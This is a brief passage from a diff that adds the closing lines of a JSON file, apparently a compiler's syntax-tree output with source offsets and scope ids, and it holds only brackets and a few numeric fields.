+								}
+							],
+							"scope": 34,
+							"src": "133:250:0"
+						}
+					],
+					"src": "32:352:0"
+				},
+				"id": 0
+			}
+		}
+	}
+}
